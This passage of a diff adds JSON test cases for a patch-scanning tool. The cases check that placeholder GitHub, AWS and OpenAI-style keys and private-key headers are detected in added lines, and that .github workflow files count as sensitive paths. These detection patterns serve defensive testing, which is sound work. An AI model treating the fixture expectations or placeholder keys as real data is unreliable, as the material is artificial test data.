+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "my key.pem.txt"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "/dev/null with a space-separated timestamp",
+   "patch": "--- /dev/null 2026-12-01 10:00:00\n+++ b/new.txt 2026-12-01 10:00:00\n@@ -0,0 +1 @@\n+a\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": true,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "new.txt 2026-12-01 10:00:00"
+     ],
+     "lines_added": 1,
+     "lines_removed": 0,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "secrets in added lines",
+   "patch": "diff --git a/src/config.py b/src/config.py\nnew file mode 100644\nindex 0000000..3333333\n--- /dev/null\n+++ b/src/config.py\n@@ -0,0 +1,7 @@\n+GH = \"ghp_AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA\"\n+PAT = \"github_pat_11ABC\"\n+AWS = \"AKIABBBBBBBBBBBBBBBB\"\n+ASIA = \"ASIACCCCCCCCCCCCCCCC\"\n+OPENAI = \"sk-dddddddddddddddddddddddd\"\n+KEY = \"\"\"-----BEGIN RSA PRIVATE KEY-----\n+clean line\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [
+      "src/config.py:1: github-token",
+      "src/config.py:2: github-pat",
+      "src/config.py:3: aws-access-key-id",
+      "src/config.py:4: aws-access-key-id",
+      "src/config.py:5: sk-api-key",
+      "src/config.py:6: private-key"
+     ],
+     "files_changed": 1,
+     "paths": [
+      "src/config.py"
+     ],
+     "lines_added": 7,
+     "lines_removed": 0,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "secret-shaped text that is not one",
+   "patch": "diff --git a/src/x.py b/src/x.py\nnew file mode 100644\nindex 0000000..3333333\n--- /dev/null\n+++ b/src/x.py\n@@ -0,0 +1,6 @@\n+xghp_AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA\n+ghp_short\n+XAKIABBBBBBBBBBBBBBBB\n+task-dddddddddddddddddddddddd\n+sk-short\n+AKIAbbbbbbbbbbbbbbbb\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": true,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "src/x.py"
+     ],
+     "lines_added": 6,
+     "lines_removed": 0,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "secrets in removed and context lines are not flagged",
+   "patch": "--- a/x\n+++ b/x\n@@ -1,2 +1,2 @@\n ghp_AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA\n-AKIABBBBBBBBBBBBBBBB\n+fine\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": true,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "x"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "secret line numbers follow the new side",
+   "patch": "--- a/x\n+++ b/x\n@@ -10,3 +20,4 @@\n a\n-b\n+c\n+sk-eeeeeeeeeeeeeeeeeeeeeeeeeeeeee\n d\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [
+      "x:22: sk-api-key"
+     ],
+     "files_changed": 1,
+     "paths": [
+      "x"
+     ],
+     "lines_added": 2,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "secret on a + line that looks like a header",
+   "patch": "--- a/x\n+++ b/x\n@@ -0,0 +1,2 @@\n++++ ghp_ZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZZ\n+--- sk-qqqqqqqqqqqqqqqqqqqqqq\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [
+      "x:1: github-token",
+      "x:2: sk-api-key"
+     ],
+     "files_changed": 1,
+     "paths": [
+      "x"
+     ],
+     "lines_added": 2,
+     "lines_removed": 0,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "more files than the lists keep",
+   "patch": "diff --git a/.github/w000.yml b/.github/w000.yml\nindex 1111111..2222222 100644\n--- a/.github/w000.yml\n+++ b/.github/w000.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w001.yml b/.github/w001.yml\nindex 1111111..2222222 100644\n--- a/.github/w001.yml\n+++ b/.github/w001.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w002.yml b/.github/w002.yml\nindex 1111111..2222222 100644\n--- a/.github/w002.yml\n+++ b/.github/w002.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w003.yml b/.github/w003.yml\nindex 1111111..2222222 100644\n--- a/.github/w003.yml\n+++ b/.github/w003.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w004.yml b/.github/w004.yml\nindex 1111111..2222222 100644\n--- a/.github/w004.yml\n+++ b/.github/w004.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w005.yml b/.github/w005.yml\nindex 1111111..2222222 100644\n--- a/.github/w005.yml\n+++ b/.github/w005.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w006.yml b/.github/w006.yml\nindex 1111111..2222222 100644\n--- a/.github/w006.yml\n+++ b/.github/w006.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w007.yml b/.github/w007.yml\nindex 1111111..2222222 100644\n--- a/.github/w007.yml\n+++ b/.github/w007.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w008.yml b/.github/w008.yml\nindex 1111111..2222222 100644\n--- a/.github/w008.yml\n+++ b/.github/w008.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w009.yml b/.github/w009.yml\nindex 1111111..2222222 100644\n--- a/.github/w009.yml\n+++ b/.github/w009.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w010.yml b/.github/w010.yml\nindex 1111111..2222222 100644\n--- a/.github/w010.yml\n+++ b/.github/w010.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w011.yml b/.github/w011.yml\nindex 1111111..2222222 100644\n--- a/.github/w011.yml\n+++ b/.github/w011.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w012.yml b/.github/w012.yml\nindex 1111111..2222222 100644\n--- a/.github/w012.yml\n+++ b/.github/w012.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w013.yml b/.github/w013.yml\nindex 1111111..2222222 100644\n--- a/.github/w013.yml\n+++ b/.github/w013.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w014.yml b/.github/w014.yml\nindex 1111111..2222222 100644\n--- a/.github/w014.yml\n+++ b/.github/w014.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w015.yml b/.github/w015.yml\nindex 1111111..2222222 100644\n--- a/.github/w015.yml\n+++ b/.github/w015.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w016.yml b/.github/w016.yml\nindex 1111111..2222222 100644\n--- a/.github/w016.yml\n+++ b/.github/w016.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w017.yml b/.github/w017.yml\nindex 1111111..2222222 100644\n--- a/.github/w017.yml\n+++ b/.github/w017.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w018.yml b/.github/w018.yml\nindex 1111111..2222222 100644\n--- a/.github/w018.yml\n+++ b/.github/w018.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w019.yml b/.github/w019.yml\nindex 1111111..2222222 100644\n--- a/.github/w019.yml\n+++ b/.github/w019.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w020.yml b/.github/w020.yml\nindex 1111111..2222222 100644\n--- a/.github/w020.yml\n+++ b/.github/w020.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w021.yml b/.github/w021.yml\nindex 1111111..2222222 100644\n--- a/.github/w021.yml\n+++ b/.github/w021.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w022.yml b/.github/w022.yml\nindex 1111111..2222222 100644\n--- a/.github/w022.yml\n+++ b/.github/w022.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w023.yml b/.github/w023.yml\nindex 1111111..2222222 100644\n--- a/.github/w023.yml\n+++ b/.github/w023.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w024.yml b/.github/w024.yml\nindex 1111111..2222222 100644\n--- a/.github/w024.yml\n+++ b/.github/w024.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w025.yml b/.github/w025.yml\nindex 1111111..2222222 100644\n--- a/.github/w025.yml\n+++ b/.github/w025.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w026.yml b/.github/w026.yml\nindex 1111111..2222222 100644\n--- a/.github/w026.yml\n+++ b/.github/w026.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w027.yml b/.github/w027.yml\nindex 1111111..2222222 100644\n--- a/.github/w027.yml\n+++ b/.github/w027.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w028.yml b/.github/w028.yml\nindex 1111111..2222222 100644\n--- a/.github/w028.yml\n+++ b/.github/w028.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w029.yml b/.github/w029.yml\nindex 1111111..2222222 100644\n--- a/.github/w029.yml\n+++ b/.github/w029.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w030.yml b/.github/w030.yml\nindex 1111111..2222222 100644\n--- a/.github/w030.yml\n+++ b/.github/w030.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w031.yml b/.github/w031.yml\nindex 1111111..2222222 100644\n--- a/.github/w031.yml\n+++ b/.github/w031.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w032.yml b/.github/w032.yml\nindex 1111111..2222222 100644\n--- a/.github/w032.yml\n+++ b/.github/w032.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w033.yml b/.github/w033.yml\nindex 1111111..2222222 100644\n--- a/.github/w033.yml\n+++ b/.github/w033.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w034.yml b/.github/w034.yml\nindex 1111111..2222222 100644\n--- a/.github/w034.yml\n+++ b/.github/w034.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w035.yml b/.github/w035.yml\nindex 1111111..2222222 100644\n--- a/.github/w035.yml\n+++ b/.github/w035.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w036.yml b/.github/w036.yml\nindex 1111111..2222222 100644\n--- a/.github/w036.yml\n+++ b/.github/w036.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w037.yml b/.github/w037.yml\nindex 1111111..2222222 100644\n--- a/.github/w037.yml\n+++ b/.github/w037.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w038.yml b/.github/w038.yml\nindex 1111111..2222222 100644\n--- a/.github/w038.yml\n+++ b/.github/w038.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w039.yml b/.github/w039.yml\nindex 1111111..2222222 100644\n--- a/.github/w039.yml\n+++ b/.github/w039.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w040.yml b/.github/w040.yml\nindex 1111111..2222222 100644\n--- a/.github/w040.yml\n+++ b/.github/w040.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w041.yml b/.github/w041.yml\nindex 1111111..2222222 100644\n--- a/.github/w041.yml\n+++ b/.github/w041.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w042.yml b/.github/w042.yml\nindex 1111111..2222222 100644\n--- a/.github/w042.yml\n+++ b/.github/w042.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w043.yml b/.github/w043.yml\nindex 1111111..2222222 100644\n--- a/.github/w043.yml\n+++ b/.github/w043.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w044.yml b/.github/w044.yml\nindex 1111111..2222222 100644\n--- a/.github/w044.yml\n+++ b/.github/w044.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w045.yml b/.github/w045.yml\nindex 1111111..2222222 100644\n--- a/.github/w045.yml\n+++ b/.github/w045.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w046.yml b/.github/w046.yml\nindex 1111111..2222222 100644\n--- a/.github/w046.yml\n+++ b/.github/w046.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w047.yml b/.github/w047.yml\nindex 1111111..2222222 100644\n--- a/.github/w047.yml\n+++ b/.github/w047.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w048.yml b/.github/w048.yml\nindex 1111111..2222222 100644\n--- a/.github/w048.yml\n+++ b/.github/w048.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w049.yml b/.github/w049.yml\nindex 1111111..2222222 100644\n--- a/.github/w049.yml\n+++ b/.github/w049.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w050.yml b/.github/w050.yml\nindex 1111111..2222222 100644\n--- a/.github/w050.yml\n+++ b/.github/w050.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w051.yml b/.github/w051.yml\nindex 1111111..2222222 100644\n--- a/.github/w051.yml\n+++ b/.github/w051.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w052.yml b/.github/w052.yml\nindex 1111111..2222222 100644\n--- a/.github/w052.yml\n+++ b/.github/w052.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w053.yml b/.github/w053.yml\nindex 1111111..2222222 100644\n--- a/.github/w053.yml\n+++ b/.github/w053.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w054.yml b/.github/w054.yml\nindex 1111111..2222222 100644\n--- a/.github/w054.yml\n+++ b/.github/w054.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w055.yml b/.github/w055.yml\nindex 1111111..2222222 100644\n--- a/.github/w055.yml\n+++ b/.github/w055.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w056.yml b/.github/w056.yml\nindex 1111111..2222222 100644\n--- a/.github/w056.yml\n+++ b/.github/w056.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w057.yml b/.github/w057.yml\nindex 1111111..2222222 100644\n--- a/.github/w057.yml\n+++ b/.github/w057.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w058.yml b/.github/w058.yml\nindex 1111111..2222222 100644\n--- a/.github/w058.yml\n+++ b/.github/w058.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w059.yml b/.github/w059.yml\nindex 1111111..2222222 100644\n--- a/.github/w059.yml\n+++ b/.github/w059.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w060.yml b/.github/w060.yml\nindex 1111111..2222222 100644\n--- a/.github/w060.yml\n+++ b/.github/w060.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w061.yml b/.github/w061.yml\nindex 1111111..2222222 100644\n--- a/.github/w061.yml\n+++ b/.github/w061.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w062.yml b/.github/w062.yml\nindex 1111111..2222222 100644\n--- a/.github/w062.yml\n+++ b/.github/w062.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w063.yml b/.github/w063.yml\nindex 1111111..2222222 100644\n--- a/.github/w063.yml\n+++ b/.github/w063.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w064.yml b/.github/w064.yml\nindex 1111111..2222222 100644\n--- a/.github/w064.yml\n+++ b/.github/w064.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w065.yml b/.github/w065.yml\nindex 1111111..2222222 100644\n--- a/.github/w065.yml\n+++ b/.github/w065.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w066.yml b/.github/w066.yml\nindex 1111111..2222222 100644\n--- a/.github/w066.yml\n+++ b/.github/w066.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w067.yml b/.github/w067.yml\nindex 1111111..2222222 100644\n--- a/.github/w067.yml\n+++ b/.github/w067.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w068.yml b/.github/w068.yml\nindex 1111111..2222222 100644\n--- a/.github/w068.yml\n+++ b/.github/w068.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w069.yml b/.github/w069.yml\nindex 1111111..2222222 100644\n--- a/.github/w069.yml\n+++ b/.github/w069.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w070.yml b/.github/w070.yml\nindex 1111111..2222222 100644\n--- a/.github/w070.yml\n+++ b/.github/w070.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w071.yml b/.github/w071.yml\nindex 1111111..2222222 100644\n--- a/.github/w071.yml\n+++ b/.github/w071.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w072.yml b/.github/w072.yml\nindex 1111111..2222222 100644\n--- a/.github/w072.yml\n+++ b/.github/w072.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w073.yml b/.github/w073.yml\nindex 1111111..2222222 100644\n--- a/.github/w073.yml\n+++ b/.github/w073.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w074.yml b/.github/w074.yml\nindex 1111111..2222222 100644\n--- a/.github/w074.yml\n+++ b/.github/w074.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w075.yml b/.github/w075.yml\nindex 1111111..2222222 100644\n--- a/.github/w075.yml\n+++ b/.github/w075.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w076.yml b/.github/w076.yml\nindex 1111111..2222222 100644\n--- a/.github/w076.yml\n+++ b/.github/w076.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w077.yml b/.github/w077.yml\nindex 1111111..2222222 100644\n--- a/.github/w077.yml\n+++ b/.github/w077.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w078.yml b/.github/w078.yml\nindex 1111111..2222222 100644\n--- a/.github/w078.yml\n+++ b/.github/w078.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w079.yml b/.github/w079.yml\nindex 1111111..2222222 100644\n--- a/.github/w079.yml\n+++ b/.github/w079.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w080.yml b/.github/w080.yml\nindex 1111111..2222222 100644\n--- a/.github/w080.yml\n+++ b/.github/w080.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w081.yml b/.github/w081.yml\nindex 1111111..2222222 100644\n--- a/.github/w081.yml\n+++ b/.github/w081.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w082.yml b/.github/w082.yml\nindex 1111111..2222222 100644\n--- a/.github/w082.yml\n+++ b/.github/w082.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w083.yml b/.github/w083.yml\nindex 1111111..2222222 100644\n--- a/.github/w083.yml\n+++ b/.github/w083.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w084.yml b/.github/w084.yml\nindex 1111111..2222222 100644\n--- a/.github/w084.yml\n+++ b/.github/w084.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w085.yml b/.github/w085.yml\nindex 1111111..2222222 100644\n--- a/.github/w085.yml\n+++ b/.github/w085.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w086.yml b/.github/w086.yml\nindex 1111111..2222222 100644\n--- a/.github/w086.yml\n+++ b/.github/w086.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w087.yml b/.github/w087.yml\nindex 1111111..2222222 100644\n--- a/.github/w087.yml\n+++ b/.github/w087.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w088.yml b/.github/w088.yml\nindex 1111111..2222222 100644\n--- a/.github/w088.yml\n+++ b/.github/w088.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w089.yml b/.github/w089.yml\nindex 1111111..2222222 100644\n--- a/.github/w089.yml\n+++ b/.github/w089.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w090.yml b/.github/w090.yml\nindex 1111111..2222222 100644\n--- a/.github/w090.yml\n+++ b/.github/w090.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w091.yml b/.github/w091.yml\nindex 1111111..2222222 100644\n--- a/.github/w091.yml\n+++ b/.github/w091.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w092.yml b/.github/w092.yml\nindex 1111111..2222222 100644\n--- a/.github/w092.yml\n+++ b/.github/w092.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w093.yml b/.github/w093.yml\nindex 1111111..2222222 100644\n--- a/.github/w093.yml\n+++ b/.github/w093.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w094.yml b/.github/w094.yml\nindex 1111111..2222222 100644\n--- a/.github/w094.yml\n+++ b/.github/w094.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w095.yml b/.github/w095.yml\nindex 1111111..2222222 100644\n--- a/.github/w095.yml\n+++ b/.github/w095.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w096.yml b/.github/w096.yml\nindex 1111111..2222222 100644\n--- a/.github/w096.yml\n+++ b/.github/w096.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w097.yml b/.github/w097.yml\nindex 1111111..2222222 100644\n--- a/.github/w097.yml\n+++ b/.github/w097.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w098.yml b/.github/w098.yml\nindex 1111111..2222222 100644\n--- a/.github/w098.yml\n+++ b/.github/w098.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w099.yml b/.github/w099.yml\nindex 1111111..2222222 100644\n--- a/.github/w099.yml\n+++ b/.github/w099.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w100.yml b/.github/w100.yml\nindex 1111111..2222222 100644\n--- a/.github/w100.yml\n+++ b/.github/w100.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w101.yml b/.github/w101.yml\nindex 1111111..2222222 100644\n--- a/.github/w101.yml\n+++ b/.github/w101.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w102.yml b/.github/w102.yml\nindex 1111111..2222222 100644\n--- a/.github/w102.yml\n+++ b/.github/w102.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w103.yml b/.github/w103.yml\nindex 1111111..2222222 100644\n--- a/.github/w103.yml\n+++ b/.github/w103.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w104.yml b/.github/w104.yml\nindex 1111111..2222222 100644\n--- a/.github/w104.yml\n+++ b/.github/w104.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w105.yml b/.github/w105.yml\nindex 1111111..2222222 100644\n--- a/.github/w105.yml\n+++ b/.github/w105.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w106.yml b/.github/w106.yml\nindex 1111111..2222222 100644\n--- a/.github/w106.yml\n+++ b/.github/w106.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w107.yml b/.github/w107.yml\nindex 1111111..2222222 100644\n--- a/.github/w107.yml\n+++ b/.github/w107.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w108.yml b/.github/w108.yml\nindex 1111111..2222222 100644\n--- a/.github/w108.yml\n+++ b/.github/w108.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w109.yml b/.github/w109.yml\nindex 1111111..2222222 100644\n--- a/.github/w109.yml\n+++ b/.github/w109.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w110.yml b/.github/w110.yml\nindex 1111111..2222222 100644\n--- a/.github/w110.yml\n+++ b/.github/w110.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w111.yml b/.github/w111.yml\nindex 1111111..2222222 100644\n--- a/.github/w111.yml\n+++ b/.github/w111.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w112.yml b/.github/w112.yml\nindex 1111111..2222222 100644\n--- a/.github/w112.yml\n+++ b/.github/w112.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w113.yml b/.github/w113.yml\nindex 1111111..2222222 100644\n--- a/.github/w113.yml\n+++ b/.github/w113.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w114.yml b/.github/w114.yml\nindex 1111111..2222222 100644\n--- a/.github/w114.yml\n+++ b/.github/w114.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w115.yml b/.github/w115.yml\nindex 1111111..2222222 100644\n--- a/.github/w115.yml\n+++ b/.github/w115.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w116.yml b/.github/w116.yml\nindex 1111111..2222222 100644\n--- a/.github/w116.yml\n+++ b/.github/w116.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w117.yml b/.github/w117.yml\nindex 1111111..2222222 100644\n--- a/.github/w117.yml\n+++ b/.github/w117.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w118.yml b/.github/w118.yml\nindex 1111111..2222222 100644\n--- a/.github/w118.yml\n+++ b/.github/w118.yml\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/.github/w119.yml b/.github/w119.yml\nindex 1111111..2222222 100644\n--- a/.github/w119.yml\n+++ b/.github/w119.yml\n@@ -1 +1 @@\n-hello\n+hello, world\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [
+      ".github/w000.yml",
+      ".github/w001.yml",
+      ".github/w002.yml",
+      ".github/w003.yml",
+      ".github/w004.yml",
+      ".github/w005.yml",
+      ".github/w006.yml",
+      ".github/w007.yml",
+      ".github/w008.yml",
+      ".github/w009.yml",
+      ".github/w010.yml",
+      ".github/w011.yml",
+      ".github/w012.yml",
+      ".github/w013.yml",
+      ".github/w014.yml",
+      ".github/w015.yml",
+      ".github/w016.yml",
+      ".github/w017.yml",
+      ".github/w018.yml",
+      ".github/w019.yml",
+      ".github/w020.yml",
+      ".github/w021.yml",
+      ".github/w022.yml",
+      ".github/w023.yml",
+      ".github/w024.yml",
+      ".github/w025.yml",
+      ".github/w026.yml",
+      ".github/w027.yml",
+      ".github/w028.yml",
+      ".github/w029.yml",
+      ".github/w030.yml",
+      ".github/w031.yml",
+      ".github/w032.yml",
+      ".github/w033.yml",
+      ".github/w034.yml",
+      ".github/w035.yml",
+      ".github/w036.yml",
+      ".github/w037.yml",
+      ".github/w038.yml",
+      ".github/w039.yml",
+      ".github/w040.yml",
+      ".github/w041.yml",
+      ".github/w042.yml",
+      ".github/w043.yml",
+      ".github/w044.yml",
+      ".github/w045.yml",
+      ".github/w046.yml",
+      ".github/w047.yml",
+      ".github/w048.yml",
+      ".github/w049.yml",
+      ".github/w050.yml",
+      ".github/w051.yml",
+      ".github/w052.yml",
+      ".github/w053.yml",
+      ".github/w054.yml",
+      ".github/w055.yml",
+      ".github/w056.yml",
+      ".github/w057.yml",
+      ".github/w058.yml",
+      ".github/w059.yml",
+      ".github/w060.yml",
+      ".github/w061.yml",
+      ".github/w062.yml",
+      ".github/w063.yml",
+      ".github/w064.yml",
